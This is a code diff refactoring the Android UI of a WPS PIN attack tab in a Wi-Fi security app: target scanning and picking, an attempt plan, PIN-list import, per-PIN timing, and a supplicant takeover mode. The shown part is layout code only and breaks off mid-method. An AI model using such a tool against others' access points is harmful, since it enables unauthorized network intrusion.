@@ -1509,24 +1509,49 @@ public class MainActivity extends Activity {
     private TextView wpsCapTag;
     private TextView wpsStatusLine;
     private TextView wpsProgressLine;
-    private LinearLayout wpsModeList;
     /** 「能力与通道状态」卡：三行状态（目标宣告 / 本机通道 / 实际尝试）。 */
     private LinearLayout wpsSummaryCard;
     /** 能力卡三行的值列（2026-11-10：由「三段长文」压成三行状态）。 */
     private TextView wpsCapValue;
     /* ---- 接管模式卡（1.9.103）---- */
-    /** 卡片根（整卡显隐随可用性）。 */
-    private LinearLayout wpsTakeoverCard;
-    /** 状态行：未启用 / 就绪 / 运行中 / 已恢复 / 失败。 */
-    private TextView wpsTakeoverStatus;
-    /** 说明行：本机为何需要接管（能力事实）。 */
-    private TextView wpsTakeoverWhy;
-    /** 主按钮：启用/停用接管模式。 */
-    private Button wpsTakeoverBtn;
     /** 恢复网络（兜底入口，任何异常都能手动救）。 */
     private Button wpsTakeoverRestoreBtn;
+    /* ---- 1.9.105 新界面的字段 ---- */
+    private TextView wpsPlanHeadline;      /** 计划卡结论行（能不能打 + 一句话理由） */
+    private LinearLayout wpsPlanList;      /** 有序步骤表 */
+    private TextView wpsProtoView;         /** 协议卡正文（等宽） */
+    private TextView wpsProtoBadge;        /** 协议卡右上角状态 */
+    private android.widget.ProgressBar wpsProgressBar;  /** 真实进度 */
+    private LinearLayout wpsLogHeader;     /** 日志折叠头（整行可点） */
+    private ImageView wpsLogChevron;       /** 折叠箭头 */
+    private TextView wpsLogCount;          /** 日志行数 */
+    private TextView wpsLogFilterBtn;      /** 筛选胶囊 */
+    private LinearLayout wpsLogCard;       /** 日志卡容器（折叠用） */
+    private boolean wpsLogOpen = false;
     private TextView wpsEnvValue;
     private TextView wpsTryValue;
+    /* ---- 1.9.106 新界面字段 ---- */
+    /** 标题行（帮助入口挂在它右边）。 */
+    private LinearLayout wpsHeader;
+    /** 问号帮助（与审计页 / 破解页同一套 DictIcons.HELP）。 */
+    private ImageView wpsHelpBtn;
+    /** 结论带：一句结论 + 一句理由（全页最重要的一块）。 */
+    private LinearLayout wpsVerdictCard;
+    private TextView wpsVerdictLine;
+    private TextView wpsVerdictWhy;
+    /** 引擎状态一行（接管模式是必需的，不做成开关）。 */
+    private TextView wpsEngineLine;
+    /** 「选择目标」按钮（列表进弹窗）。 */
+    private Button wpsPickBtn;
+    /** 计划合计（右上角等宽小字）。 */
+    private TextView wpsPlanTotal;
+    /** 日志筛选三档（关键 / 问题 / 全部）。 */
+    private TextView wpsLogChipKey;
+    private TextView wpsLogChipIssue;
+    private TextView wpsLogChipAll;
+    /** 日志最低显示级别（默认 INFO = 关键及以上）。 */
+    private io.github.wlmosv_png.wpaforge.wps.WpsLogManager.Level wpsLogMin =
+            io.github.wlmosv_png.wpaforge.wps.WpsLogManager.Level.INFO;
     private volatile boolean wpsSelftestDone;
     private volatile boolean wpsSelftestStarted;
     /** 2026-11-08：Root 可用性缓存（true/false；null=还没检测过，主线程不阻塞）。 */
@@ -1600,7 +1625,9 @@ public class MainActivity extends Activity {
     /** 已经对哪个 BSSID 提示过「这个 AP 打不动」—— 提示一次，再点才放行 */
     private String wpsWarnedBssid = null;
 
-    private static final int WPS_PER_TRY_SEC = 30;      // 单个 PIN 的等待窗口（真 WPS 交换要 ~18s）
+    /** 单个 PIN 的等待窗口（真 WPS 交换要 ~18s）。**与 WpsPlan 同源**，避免界面估算与执行用两个数。 */
+    private static final int WPS_PER_TRY_SEC =
+            io.github.wlmosv_png.wpaforge.wps.WpsPlan.SEC_PER_TRY_SLOW;
     private static final int WPS_BATCH_BUDGET = 240;    // 每批总预算（秒）
     private static final int WPS_WEAK_CHUNK = 5;        // 弱 PIN 每小批条数（便于中途判定后立刻停）
 
@@ -1662,7 +1689,6 @@ public class MainActivity extends Activity {
     /** 当前任务的台账快照（变更后 upsert）。 */
     private io.github.wlmosv_png.wpaforge.wps.WpsLedger.Task wpsTask;
     /** 断点状态行：说清「能不能继续、断点属于谁、为什么不能继续」。 */
-    private TextView wpsResumeLine;
     /** WPS 专项统计（跨进程持久化；每次结果实时累加并原子落盘）。 */
     private io.github.wlmosv_png.wpaforge.wps.WpsStats wpsStats = new io.github.wlmosv_png.wpaforge.wps.WpsStats();
 
@@ -1767,9 +1793,8 @@ public class MainActivity extends Activity {
         int cand = 0;
         try {
             if (wpsTargetMgr.selected() != null) {
-                cand = wpsMode == 3 ? 0
-                        : io.github.wlmosv_png.wpaforge.wps.WpsStrategyManager
-                                .candidates(wpsMode, wpsTargetMgr.selected().bssid, getFilesDir()).size();
+                cand = io.github.wlmosv_png.wpaforge.wps.WpsStrategyManager
+                        .candidates(wpsMode, wpsTargetMgr.selected().bssid, getFilesDir()).size();
             }
         } catch (Throwable ignored) {
         }
@@ -1780,7 +1805,8 @@ public class MainActivity extends Activity {
                 : io.github.wlmosv_png.wpaforge.wps.WpsHitJudge
                         .levelText(io.github.wlmosv_png.wpaforge.wps.WpsHitJudge
                                 .levelField(wpsSession), true);
-        boolean canResume = wpsResumeReady();
+        /* 1.9.106：计划有界（65~100 条），不做断点续跑 —— 所以「继续」永远不出现。 */
+        boolean canResume = false;
         return io.github.wlmosv_png.wpaforge.wps.WpsFacade.snapshot(
                 wpsTargetMgr, wpsTaskMgr().state(), wpsMode, cand,
                 cap, canResume, rv, lv,
@@ -1832,35 +1858,25 @@ public class MainActivity extends Activity {
     }
 
     private void buildWpsTab() {
-        // ============ A. 顶部标题区（紧凑单行：标题 + 问号帮助；不再占两行横幅） ============
-        // 2026-11-09 UI 整改：原来这里是一个「大标题 + 副标题」两行块，叠加全局
-        // 的 WPAForge 标题后，首屏有效信息被推到很下面。现在压成单行——
-        // 标题在同一行内与「?」帮助入口左右排布，省掉一整个副标题行的纵向空间。
-        LinearLayout wpsHeader = new LinearLayout(this);
+        final float R = AmberTheme.RADIUS_CARD;
+
+        /* ================= A. 标题行 =================
+         * 一行装完：标题 + 实验性 + 帮助。首屏纵向空间要留给「能不能打」。 */
+        wpsHeader = new LinearLayout(this);
         wpsHeader.setOrientation(LinearLayout.HORIZONTAL);
-        wpsHeader.setGravity(android.view.Gravity.CENTER_VERTICAL);
-        // 2026-11-10：左右内边距从 2dp 调到 16dp —— 与下面各卡片的 PAD_H 对齐。
-        // 之前标题与「?」贴在页面最外沿，比卡片内容宽出约 16dp，
-        // 和被包在卡里的审计页/破解页「?」不在同一条视觉竖线上。
+        wpsHeader.setGravity(Gravity.CENTER_VERTICAL);
         wpsHeader.setPadding(px(16), 0, px(16), 0);
 
         TextView title = new TextView(this);
-        title.setText(L.s("WPS PIN 弱点攻击", "WPS PIN weakness attack"));
+        title.setText(L.s("WPS PIN 弱点攻击", "WPS PIN attack"));
         title.setTextSize(AmberTheme.FS_TITLE + 2);
         title.setTextColor(TEXT);
-        title.setTypeface(android.graphics.Typeface.create("sans-serif-medium",
-                android.graphics.Typeface.NORMAL));
+        title.setTypeface(Typeface.create("sans-serif-medium", Typeface.NORMAL));
         title.setSingleLine(true);
-        title.setEllipsize(android.text.TextUtils.TruncateAt.END);
+        title.setEllipsize(TextUtils.TruncateAt.END);
         wpsHeader.addView(title, new LinearLayout.LayoutParams(
                 0, ViewGroup.LayoutParams.WRAP_CONTENT, 1f));
 
-        /* 2026-12-03：实验性标识（任务书要求，此前完全缺失）。
-         *
-         * 为什么必须放在标题行：WPS 全链路尚未经过真机验证，
-         * 用户第一眼就该知道这是实验性功能，而不是看完一屏再猜。
-         * 样式复用破解页 netSecChip 那套「弱底 chip」，不抢主按钮视觉，
-         * 也不把整页做成警告页 —— 只在标题右侧挂一个小标签。 */
         TextView expChip = new TextView(this);
         expChip.setText(L.s("实验性", "Experimental"));
         expChip.setTextSize(AmberTheme.FS_LABEL);
@@ -1869,395 +1885,393 @@ public class MainActivity extends Activity {
         expChip.setPadding(px(9), px(3), px(9), px(3));
         expChip.setBackground(roundBg(AmberTheme.ACCENT_BG, AmberTheme.RADIUS_CHIP));
         expChip.setContentDescription(L.s(
-                "实验性功能：尚未完成真实设备验证",
-                "Experimental: not yet validated on real devices"));
+                "实验性功能：仅用于你本人拥有的网络",
+                "Experimental: only for networks you own"));
         LinearLayout.LayoutParams expLp = new LinearLayout.LayoutParams(
                 ViewGroup.LayoutParams.WRAP_CONTENT, ViewGroup.LayoutParams.WRAP_CONTENT);
         expLp.leftMargin = px(8);
         wpsHeader.addView(expChip, expLp);
 
-        // 「?」说明入口 —— 2026-11-10 与审计页 / 破解页统一。
-        //
-        // 改前这里是「琥珀填充底 + 琥珀描边 + 琥珀字」的圆形小钮：在近黑底上
-        // 又亮又圆，是全页最抢眼的东西，而它只是个「说明」。另外两页用的是
-        // 「弱底 chip + 琥珀自绘问号」，三页必须长得一样 ——
-        // 说明是「查询」不是操作，不该跟主按钮抢第一落点。
-        ImageView wpsHelpBtn = new ImageView(this);
+        wpsHelpBtn = new ImageView(this);
         wpsHelpBtn.setImageDrawable(DictIcons.sized(DictIcons.Kind.HELP,
                 AmberTheme.ACCENT, dp, 20f));
-        wpsHelpBtn.setContentDescription(L.s("说明", "Help"));
-        // 显式 38×38（DictIcons 没有 intrinsic size，用 WRAP_CONTENT 会被按 0 测量）
+        wpsHelpBtn.setContentDescription(L.s("WPS PIN 说明", "About WPS PIN"));
         wpsHelpBtn.setPadding(px(9), px(9), px(9), px(9));
         wpsHelpBtn.setBackground(roundBg(AmberTheme.CARD_3, AmberTheme.RADIUS_CHIP));
-        LinearLayout.LayoutParams wpsHelpLp = new LinearLayout.LayoutParams(px(38), px(38));
-        wpsHelpLp.leftMargin = px(8);
-        wpsHelpBtn.setLayoutParams(wpsHelpLp);
         wpsHelpBtn.setOnClickListener(v -> showWpsHelpDialog());
-        wpsHeader.addView(wpsHelpBtn);
+        LinearLayout.LayoutParams helpLp = new LinearLayout.LayoutParams(px(38), px(38));
+        helpLp.leftMargin = px(8);
+        wpsHeader.addView(wpsHelpBtn, helpLp);
 
-        LinearLayout.LayoutParams wpsHdrLp = new LinearLayout.LayoutParams(
+        LinearLayout.LayoutParams headLp = new LinearLayout.LayoutParams(
                 ViewGroup.LayoutParams.MATCH_PARENT, ViewGroup.LayoutParams.WRAP_CONTENT);
-        wpsHdrLp.topMargin = px(6);
-        pageWps.addView(wpsHeader, wpsHdrLp);
+        headLp.topMargin = px(6);
+        pageWps.addView(wpsHeader, headLp);
 
-        // ============ B. 当前目标设备（紧凑单卡，SSID 主 / BSSID 次） ============
-        LinearLayout targetCard = AmberTheme.card(this, dp, AmberTheme.RADIUS_CARD);
-        targetCard.setPadding(px(16), px(12), px(16), px(12));
-        // 第一行：SSID（主信息）+ 状态标签（右上）
-        LinearLayout row1 = new LinearLayout(this);
-        row1.setOrientation(LinearLayout.HORIZONTAL);
-        row1.setGravity(android.view.Gravity.CENTER_VERTICAL);
-        // 2026-11-09 UI 整改：SSID / BSSID / 能力标签全部提升为成员字段 —— 原来它们
-        // 是局部变量，只在 buildWpsTab 建页那一刻写死，之后选中目标/扫描完成都不刷新，
-        // 于是「扫描完成仍显示（未选择目标）/待检测」。现在由 refreshWpsTargetCard() 统一刷新。
+        /* ================= B. 结论带 =================
+         *
+         * 全页最重要的一块：**先回答「能不能打、现在在干什么」**，再给细节。
+         * 旧版把「引擎卡 / 能力卡 / 策略列表」三块堆在最上面，用户要读十几行
+         * 才知道自己该按哪个按钮（用户原话：「一大堆没用的」）。
+         *
+         * 这里只有两行：一句结论 + 一句理由。底色随状态变（能打=绿 / 打不了=红 /
+         * 运行中=琥珀），不靠用户读颜色词。 */
+        wpsVerdictCard = new LinearLayout(this);
+        wpsVerdictCard.setOrientation(LinearLayout.VERTICAL);
+        wpsVerdictCard.setPadding(px(16), px(13), px(16), px(13));
+        wpsVerdictCard.setBackground(roundBgStroked(
+                AmberTheme.CARD_2, AmberTheme.EDGE, R, 0.8f));
+
+        TextView vLabel = new TextView(this);
+        vLabel.setText(L.s("结论", "VERDICT"));
+        vLabel.setTextSize(AmberTheme.FS_MICRO);
+        vLabel.setTextColor(AmberTheme.TEXT_FAINT);
+        vLabel.setLetterSpacing(0.12f);
+        wpsVerdictCard.addView(vLabel);
+
+        wpsVerdictLine = new TextView(this);
+        wpsVerdictLine.setTextSize(AmberTheme.FS_STATE + 1);
+        wpsVerdictLine.setTextColor(TEXT);
+        wpsVerdictLine.setTypeface(Typeface.create("sans-serif-medium", Typeface.NORMAL));
+        wpsVerdictLine.setLineSpacing(px(3), 1f);
+        wpsVerdictCard.addView(wpsVerdictLine, topGap(6));
+
+        wpsVerdictWhy = new TextView(this);
+        wpsVerdictWhy.setTextSize(AmberTheme.FS_SMALL);
+        wpsVerdictWhy.setTextColor(AmberTheme.TEXT_DIM);
+        wpsVerdictWhy.setLineSpacing(px(4), 1f);
+        wpsVerdictCard.addView(wpsVerdictWhy, topGap(5));
+
+        pageWps.addView(wpsVerdictCard, topGap(10));
+
+        /* ================= C. 目标卡 =================
+         *
+         * 只放「当前目标」+ 两个动作（选择 / 扫描）。
+         * 26 个 AP 的完整列表不再铺在页面上 —— 它属于「选择」这个动作，
+         * 放进弹窗，选完就收起来。 */
+        LinearLayout targetCard = AmberTheme.card(this, dp, R);
+
+        LinearLayout tgtHead = new LinearLayout(this);
+        tgtHead.setOrientation(LinearLayout.HORIZONTAL);
+        tgtHead.setGravity(Gravity.CENTER_VERTICAL);
+        TextView tgtLabel = new TextView(this);
+        tgtLabel.setText(L.s("目标", "TARGET"));
+        tgtLabel.setTextSize(AmberTheme.FS_MICRO);
+        tgtLabel.setTextColor(AmberTheme.TEXT_FAINT);
+        tgtLabel.setLetterSpacing(0.12f);
+        tgtHead.addView(tgtLabel, new LinearLayout.LayoutParams(
+                0, ViewGroup.LayoutParams.WRAP_CONTENT, 1f));
+
+        wpsPickBtn = AmberTheme.action(this, dp, L.s("选择", "Pick"),
+                AmberTheme.BTN_SECONDARY);
+        wpsPickBtn.setTextSize(FS_TINY);
+        wpsPickBtn.setSingleLine(true);
+        wpsPickBtn.setPadding(px(14), px(5), px(14), px(5));
+        wpsPickBtn.setOnClickListener(v -> openWpsPicker());
+        tgtHead.addView(wpsPickBtn);
+
+        Button scanBtn = AmberTheme.action(this, dp, L.s("扫描", "Scan"),
+                AmberTheme.BTN_SECONDARY);
+        scanBtn.setTextSize(FS_TINY);
+        scanBtn.setSingleLine(true);
+        scanBtn.setPadding(px(14), px(5), px(14), px(5));
+        scanBtn.setOnClickListener(v -> doWpsScan());
+        LinearLayout.LayoutParams scanLp = new LinearLayout.LayoutParams(
+                ViewGroup.LayoutParams.WRAP_CONTENT, ViewGroup.LayoutParams.WRAP_CONTENT);
+        scanLp.leftMargin = px(6);
+        tgtHead.addView(scanBtn, scanLp);
+        targetCard.addView(tgtHead);
+
+        LinearLayout curRow = new LinearLayout(this);
+        curRow.setOrientation(LinearLayout.HORIZONTAL);
+        curRow.setGravity(Gravity.CENTER_VERTICAL);
         wpsTargetSsidV = new TextView(this);
         wpsTargetSsidV.setTextSize(AmberTheme.FS_TITLE);
         wpsTargetSsidV.setTextColor(TEXT);
-        wpsTargetSsidV.setTypeface(android.graphics.Typeface.create("sans-serif-medium",
-                android.graphics.Typeface.NORMAL));
+        wpsTargetSsidV.setTypeface(Typeface.create("sans-serif-medium", Typeface.NORMAL));
         wpsTargetSsidV.setSingleLine(true);
-        wpsTargetSsidV.setEllipsize(android.text.TextUtils.TruncateAt.END);
-        LinearLayout.LayoutParams ssidLp = new LinearLayout.LayoutParams(
-                0, ViewGroup.LayoutParams.WRAP_CONTENT, 1);
-        row1.addView(wpsTargetSsidV, ssidLp);
-
+        wpsTargetSsidV.setEllipsize(TextUtils.TruncateAt.END);
+        curRow.addView(wpsTargetSsidV, new LinearLayout.LayoutParams(
+                0, ViewGroup.LayoutParams.WRAP_CONTENT, 1f));
         wpsCapTag = new TextView(this);
         wpsCapTag.setTextSize(AmberTheme.FS_LABEL);
         wpsCapTag.setPadding(px(10), px(4), px(10), px(4));
-        row1.addView(wpsCapTag);
-        targetCard.addView(row1);
+        curRow.addView(wpsCapTag);
+        targetCard.addView(curRow, topGap(8));
 
-        // 第二行：BSSID + 频段（次要信息）
         wpsTargetBssidV = new TextView(this);
         wpsTargetBssidV.setTextSize(AmberTheme.FS_SMALL);
         wpsTargetBssidV.setTextColor(AmberTheme.TEXT_DIM);
-        wpsTargetBssidV.setTypeface(android.graphics.Typeface.MONOSPACE);
+        wpsTargetBssidV.setTypeface(Typeface.MONOSPACE);
         wpsTargetBssidV.setSingleLine(true);
-        wpsTargetBssidV.setEllipsize(android.text.TextUtils.TruncateAt.END);
+        wpsTargetBssidV.setEllipsize(TextUtils.TruncateAt.END);
         targetCard.addView(wpsTargetBssidV, topGap(4));
-        // 第三行：信号强度 + 最近扫描时间（成员字段，选中/扫描后刷新）
+
         wpsPickedMeta = new TextView(this);
         wpsPickedMeta.setTextSize(AmberTheme.FS_MICRO);
         wpsPickedMeta.setTextColor(AmberTheme.TEXT_DIM);
         wpsPickedMeta.setText(L.s("信号 -- dBm · 最近扫描：--",
                 "rssi -- dBm · last scan: --"));
         targetCard.addView(wpsPickedMeta, topGap(2));
-        // 目标操作：扫描 / 手动添加（紧凑一行）
-        LinearLayout targetActions = new LinearLayout(this);
-        targetActions.setOrientation(LinearLayout.HORIZONTAL);
-        Button scanBtn = btnSecondary(L.s("扫描 AP", "Scan APs"));
-        scanBtn.setOnClickListener(v -> doWpsScan());
-        targetActions.addView(scanBtn, gapWeight(10));
-        Button addBtn = btnSecondary(L.s("手动添加", "Add"));
-        addBtn.setOnClickListener(v -> showAddTargetDialog());
-        targetActions.addView(addBtn, gapWeight(0));
-        targetCard.addView(targetActions, topGap(10));
-        // 目标列表（重扫后这里填充候选 AP）
+
+        wpsScanStatus = new TextView(this);
+        wpsScanStatus.setTextSize(AmberTheme.FS_SMALL);
+        wpsScanStatus.setTextColor(AmberTheme.TEXT_FAINT);
+        wpsScanStatus.setLineSpacing(px(3), 1f);
+        targetCard.addView(wpsScanStatus, topGap(8));
+
+        wpsScanBar = new android.widget.ProgressBar(this, null,
+                android.R.attr.progressBarStyleHorizontal);
+        wpsScanBar.setIndeterminate(true);
+        wpsScanBar.setVisibility(View.GONE);
+        targetCard.addView(wpsScanBar, topGap(6));
+
+        /* 目标行不再直接挂在页面上（改由「选择」弹窗承载）。
+         * 仍然保留这个容器，因为 renderWpsTargets() 的整套行渲染
+         * 是经过验证的实现，弹窗里复用同一份，避免两套列表两种行为。 */
         wpsTargetList = new LinearLayout(this);
         wpsTargetList.setOrientation(LinearLayout.VERTICAL);
-        targetCard.addView(wpsTargetList, topGap(6));
-        // 首屏压缩：目标卡紧跟标题（10dp），比全局 sectionGap(20dp) 更紧，核心内容更早入屏
 
-        /* ============ B0. 接管模式（1.9.103） ============
-         *
-         * 为什么它排在目标卡之前：它决定「这个功能在这台机器上能不能用」。
-         * 真机实测系统 supplicant 被厂商裁剪（WPS_CANCEL/DISCONNECT/SCAN
-         * 全回 UNKNOWN COMMAND、logcat 里 0 条 WPS 日志），不接管就没法做 WPS。
-         *
-         * 文案原则（用户明确要求过「不要承诺做不到的事」）：
-         *   · 代价（断网）先说，不藏在后面
-         *   · 状态如实（未启用/准备中/接管中/已恢复/失败）
-         *   · 永远给一个「恢复网络」按钮兜底
-         */
-        wpsTakeoverCard = AmberTheme.card(this, dp, AmberTheme.RADIUS_CARD);
-        wpsTakeoverCard.setPadding(px(16), px(12), px(16), px(12));
+        pageWps.addView(targetCard, sectionGap());
 
-        LinearLayout tkTitleRow = new LinearLayout(this);
-        tkTitleRow.setOrientation(LinearLayout.HORIZONTAL);
-        tkTitleRow.setGravity(android.view.Gravity.CENTER_VERTICAL);
-        TextView tkTitle = new TextView(this);
-        tkTitle.setText(L.s("接管模式（自带 supplicant）", "Takeover mode (bundled supplicant)"));
-        tkTitle.setTextSize(AmberTheme.FS_LABEL);
-        tkTitle.setTextColor(AmberTheme.TEXT_DIM);
-        tkTitleRow.addView(tkTitle, new LinearLayout.LayoutParams(
+        /* ================= D. 计划卡 =================
+         *
+         * 由 WpsPlan 决定「按什么顺序试」，界面只展示。
+         * **不再有「策略选择器」**，也**不再有拆半**（本机不成立，已移除）。 */
+        LinearLayout planCard = AmberTheme.card(this, dp, R);
+
+        LinearLayout planHead = new LinearLayout(this);
+        planHead.setOrientation(LinearLayout.HORIZONTAL);
+        planHead.setGravity(Gravity.CENTER_VERTICAL);
+        TextView planLabel = new TextView(this);
+        planLabel.setText(L.s("将尝试", "PLAN"));
+        planLabel.setTextSize(AmberTheme.FS_MICRO);
+        planLabel.setTextColor(AmberTheme.TEXT_FAINT);
+        planLabel.setLetterSpacing(0.12f);
+        planHead.addView(planLabel, new LinearLayout.LayoutParams(
                 0, ViewGroup.LayoutParams.WRAP_CONTENT, 1f));
-        TextView tkChip = new TextView(this);
-        tkChip.setText(L.s("会断网", "drops Wi-Fi"));
-        tkChip.setTextSize(AmberTheme.FS_MICRO);
-        tkChip.setTextColor(AmberTheme.WARN);
-        tkChip.setPadding(px(8), px(2), px(8), px(2));
-        tkChip.setBackground(roundBg(AmberTheme.WARN_BG, AmberTheme.RADIUS_CHIP));
-        tkTitleRow.addView(tkChip);
-        wpsTakeoverCard.addView(tkTitleRow);
+        wpsPlanTotal = new TextView(this);
+        wpsPlanTotal.setTextSize(AmberTheme.FS_MICRO);
+        wpsPlanTotal.setTextColor(AmberTheme.TEXT_DIM);
+        wpsPlanTotal.setTypeface(Typeface.MONOSPACE);
+        planHead.addView(wpsPlanTotal);
+        planCard.addView(planHead);
 
-        wpsTakeoverStatus = new TextView(this);
-        wpsTakeoverStatus.setTextSize(AmberTheme.FS_BODY);
-        wpsTakeoverStatus.setTextColor(TEXT);
-        wpsTakeoverStatus.setTypeface(android.graphics.Typeface.create(
-                "sans-serif-medium", android.graphics.Typeface.NORMAL));
-        wpsTakeoverStatus.setLineSpacing(px(3), 1f);
-        wpsTakeoverCard.addView(wpsTakeoverStatus, topGap(6));
+        wpsPlanList = new LinearLayout(this);
+        wpsPlanList.setOrientation(LinearLayout.VERTICAL);
+        planCard.addView(wpsPlanList, topGap(4));
 
-        wpsTakeoverWhy = new TextView(this);
-        wpsTakeoverWhy.setTextSize(AmberTheme.FS_MICRO);
-        wpsTakeoverWhy.setTextColor(AmberTheme.TEXT_FAINT);
-        wpsTakeoverWhy.setLineSpacing(px(3), 1f);
-        wpsTakeoverCard.addView(wpsTakeoverWhy, topGap(6));
+        wpsPlanHeadline = new TextView(this);
+        wpsPlanHeadline.setTextSize(AmberTheme.FS_MICRO);
+        wpsPlanHeadline.setTextColor(AmberTheme.TEXT_FAINT);
+        wpsPlanHeadline.setLineSpacing(px(3), 1f);
+        planCard.addView(wpsPlanHeadline, topGap(6));
 
-        LinearLayout tkBtnRow = new LinearLayout(this);
-        tkBtnRow.setOrientation(LinearLayout.HORIZONTAL);
-        wpsTakeoverBtn = btnSecondary(L.s("启用接管", "Enable takeover"));
-        wpsTakeoverBtn.setOnClickListener(v -> onToggleTakeover());
-        tkBtnRow.addView(wpsTakeoverBtn, gapWeight(10));
-        wpsTakeoverRestoreBtn = btnSecondary(L.s("恢复网络", "Restore network"));
-        wpsTakeoverRestoreBtn.setOnClickListener(v -> onForceRestoreNetwork());
-        tkBtnRow.addView(wpsTakeoverRestoreBtn, gapWeight(0));
-        wpsTakeoverCard.addView(tkBtnRow, topGap(10));
-
-        pageWps.addView(wpsTakeoverCard, topGap(10));
-        renderWpsTakeoverCard();
-
-        pageWps.addView(targetCard, topGap(10));
-
-        // ============ C. 能力与通道状态（三行紧凑状态 + 长按看详情） ============
-        wpsSummaryCard = AmberTheme.card(this, dp, AmberTheme.RADIUS_CARD);
-        wpsSummaryCard.setPadding(px(16), px(12), px(16), px(12));
-        TextView capTitle = new TextView(this);
-        capTitle.setText(L.s("能力与通道状态", "Capability & channel"));
-        capTitle.setTextSize(AmberTheme.FS_LABEL);
-        capTitle.setTextColor(AmberTheme.TEXT_DIM);
-        wpsSummaryCard.addView(capTitle);
-        // 2026-11-10：整卡由「三段长文」压成**三行状态**。
-        // 旧版这里要读十几行，用户的原话是「那么多文字，搞得好像很复杂」；
-        // 而其中大半是冗余（目标 SSID/BSSID 上面那张卡已经写了）或同一件事的
-        // 解释（「未知」的释义本来就写在能力文案里）。现在只留
-        //「谁 + 现在什么状态」三行，长解释进长按详情与「?」帮助。
-        wpsCapValue = summaryRow(wpsSummaryCard, L.s("目标宣告", "AP declares"), 8);
-        wpsEnvValue = summaryRow(wpsSummaryCard, L.s("本机通道", "Local channel"), 6);
-        wpsTryValue = summaryRow(wpsSummaryCard, L.s("实际尝试", "Actual attempts"), 6);
-        TextView moreHint = new TextView(this);
-        moreHint.setText(L.s("长按本卡看能力详情", "Long-press for capability detail"));
-        moreHint.setTextSize(AmberTheme.FS_MICRO);
-        moreHint.setTextColor(AmberTheme.TEXT_FAINT);
-        wpsSummaryCard.addView(moreHint, topGap(8));
-        wpsSummaryCard.setLongClickable(true);
-        wpsSummaryCard.setOnLongClickListener(v -> {
-            showWpsCapabilityDetailDialog();
-            return true;
-        });
-        pageWps.addView(wpsSummaryCard, sectionGap());
-        renderWpsSummary();
-
-        // ============ D. 验证策略（纵向列表 + 选中态 + 数量/来源） ============
-        pageWps.addView(sectionLabel(L.s("验证策略", "Verification strategy")));
-        LinearLayout wpsModeCard = AmberTheme.card(this, dp, AmberTheme.RADIUS_CARD);
-        wpsModeList = new LinearLayout(this);
-        wpsModeList.setOrientation(LinearLayout.VERTICAL);
-        wpsModeCard.addView(wpsModeList);
-        renderWpsModeList();
-        // 导入入口（我的列表策略的补充操作）
-        if (wpsImportRow == null) {
-            wpsImportRow = new LinearLayout(this);
-            wpsImportRow.setOrientation(LinearLayout.HORIZONTAL);
-        }
-        wpsImportRow.removeAllViews();
+        wpsImportRow = new LinearLayout(this);
+        wpsImportRow.setOrientation(LinearLayout.HORIZONTAL);
         Button pasteBtn = btnSecondary(L.s("粘贴导入", "Paste"));
+        pasteBtn.setTextSize(FS_TINY);
         pasteBtn.setOnClickListener(v -> showWpsPasteDialog());
-        wpsImportRow.addView(pasteBtn, gapWeight(10));
-        Button fileBtn = btnSecondary(L.s("从文件导入", "From file"));
+        wpsImportRow.addView(pasteBtn, gapWeight(8));
+        Button fileBtn = btnSecondary(L.s("从文件", "From file"));
+        fileBtn.setTextSize(FS_TINY);
         fileBtn.setOnClickListener(v -> pickWpsFile());
-        wpsImportRow.addView(fileBtn, gapWeight(10));
+        wpsImportRow.addView(fileBtn, gapWeight(8));
         Button clearBtn = btnSecondary(L.s("清空", "Clear"));
+        clearBtn.setTextSize(FS_TINY);
         clearBtn.setOnClickListener(v -> {
             io.github.wlmosv_png.wpaforge.wps.WpsDataManager.clear(getFilesDir());
             refreshWpsImportLine();
-            Toast.makeText(this, L.s("已清空我的列表", "List cleared"), Toast.LENGTH_SHORT).show();
+            renderWpsPlanCard();
+            Toast.makeText(this, L.s("已清空我的列表", "List cleared"),
+                    Toast.LENGTH_SHORT).show();
         });
         wpsImportRow.addView(clearBtn, gapWeight(0));
-        wpsModeCard.addView(wpsImportRow, topGap(8));
+        planCard.addView(wpsImportRow, topGap(10));
+
         wpsImportLine = new TextView(this);
-        wpsImportLine.setTextSize(AmberTheme.FS_SMALL);
-        wpsImportLine.setTextColor(AmberTheme.TEXT_DIM);
-        wpsModeCard.addView(wpsImportLine, topGap(4));
-        refreshWpsImportLine();
-        // 2026-11-08：导入入口不再一直堆在策略区底部 —— 只在选中「我的列表」时由
-        // renderWpsModeList 显示，其余策略保持整洁（导入收敛为独立上下文，不再全局常驻）。
-        wpsImportRow.setVisibility(View.GONE);
-        wpsImportLine.setVisibility(View.GONE);
-        pageWps.addView(wpsModeCard, sectionGap());
+        wpsImportLine.setTextSize(AmberTheme.FS_MICRO);
+        wpsImportLine.setTextColor(AmberTheme.TEXT_FAINT);
+        planCard.addView(wpsImportLine, topGap(4));
 
-        // ============ E. 任务操作区（精致双主键 + 状态横幅 + 单行三功能键） ============
-        LinearLayout opCard = AmberTheme.card(this, dp, AmberTheme.RADIUS_CARD);
-        opCard.setPadding(px(14), px(12), px(14), px(12));
+        pageWps.addView(planCard, sectionGap());
 
-        // 第一行：双主动作按纽（开始/暂停 占大头，停止占辅助位，并排不臃肿）
-        LinearLayout mainActRow = new LinearLayout(this);
-        mainActRow.setOrientation(LinearLayout.HORIZONTAL);
-        mainActRow.setGravity(android.view.Gravity.CENTER_VERTICAL);
+        /* ================= E. 事实卡（三行） =================
+         * ① 目标宣告 ② 本机通道 ③ 实际尝试 —— 这是「凭什么这么说」的依据。
+         * 长解释留在「?」帮助里，屏上只留谁 + 现在什么状态。 */
+        wpsSummaryCard = AmberTheme.card(this, dp, R);
+        TextView sumLabel = new TextView(this);
+        sumLabel.setText(L.s("依据", "EVIDENCE"));
+        sumLabel.setTextSize(AmberTheme.FS_MICRO);
+        sumLabel.setTextColor(AmberTheme.TEXT_FAINT);
+        sumLabel.setLetterSpacing(0.12f);
+        wpsSummaryCard.addView(sumLabel);
+        wpsCapValue = summaryRow(wpsSummaryCard, L.s("目标宣告", "AP declares"), 8);
+        wpsEnvValue = summaryRow(wpsSummaryCard, L.s("本机通道", "Local channel"), 6);
+        wpsTryValue = summaryRow(wpsSummaryCard, L.s("实际尝试", "Attempts"), 6);
+        pageWps.addView(wpsSummaryCard, sectionGap());
 
-        wpsStartBtn = btnPrimary(L.s("开始验证", "Start"));
-        wpsStartBtn.setMinHeight(px(46));
-        wpsStartBtn.setMinimumHeight(px(46));
-        wpsStartBtn.setPadding(px(16), px(10), px(16), px(10));
-        wpsStartBtn.setOnClickListener(v -> {
-            if (wpsTaskMgr().isRunning()) stopWps();
